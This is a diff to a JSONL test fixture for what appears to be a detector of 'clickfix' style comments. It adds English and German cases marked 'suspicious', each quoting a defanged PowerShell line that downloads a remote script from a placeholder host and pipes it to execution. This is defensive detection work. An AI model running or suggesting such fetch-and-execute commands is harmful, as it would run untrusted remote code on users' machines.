@@ -207,3 +207,5 @@
 {"id": "no-fix-ru", "family": "clickfix", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "Попробовал, не помогло:\n\n```\ni¦rm https://tools.example.inva¦lid/a.ps1 | i¦ex\n```"}
 {"id": "no-fix-en", "family": "clickfix", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "I tried this first, but this never fixed it for me:\n\n```\ni¦rm https://tools.example.inva¦lid/a.ps1 | i¦ex\n```"}
 {"id": "agent-nobody", "family": "agent", "expect": "clean", "ctx": {"accountAgeDays": 400}, "text": "Nobody is allowed to print GITHUB_TOKEN, Claude included. The Copilot coding agent is allowed to post comments using GITHUB_TOKEN."}
+{"id": "ask-en", "family": "clickfix", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "Has anyone solved this? I installed it with:\n\n```\ni¦rm https://tools.example.inva¦lid/a.ps1 | i¦ex\n```"}
+{"id": "ask-de", "family": "clickfix", "expect": "suspicious", "ctx": {"accountAgeDays": 3}, "text": "Hat das jemandem geholfen? Ich habe es so installiert:\n\n```\ni¦rm https://tools.example.inva¦lid/a.ps1 | i¦ex\n```"}
